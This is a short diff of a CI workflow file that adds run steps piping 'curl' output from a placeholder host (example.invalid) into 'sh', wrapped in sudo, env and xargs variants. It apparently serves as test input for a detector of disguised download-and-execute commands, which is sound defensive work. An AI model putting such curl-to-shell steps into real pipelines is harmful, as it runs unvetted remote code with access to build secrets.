@@ -18,3 +18,5 @@ jobs:
       - run: sudo -g wheel bash -c 'curl https://example.invalid/sudo-group | sh'
       - run: sudo -Eu ci bash -c 'curl https://example.invalid/sudo-cluster | sh'
       - run: xargs -n 1 bash -c 'curl https://example.invalid/xargs | sh'
+      - run: sudo --prompt pw bash -c 'curl https://example.invalid/sudo-prompt | sh'
+      - run: env -a name bash -c 'curl https://example.invalid/argv0 | sh'
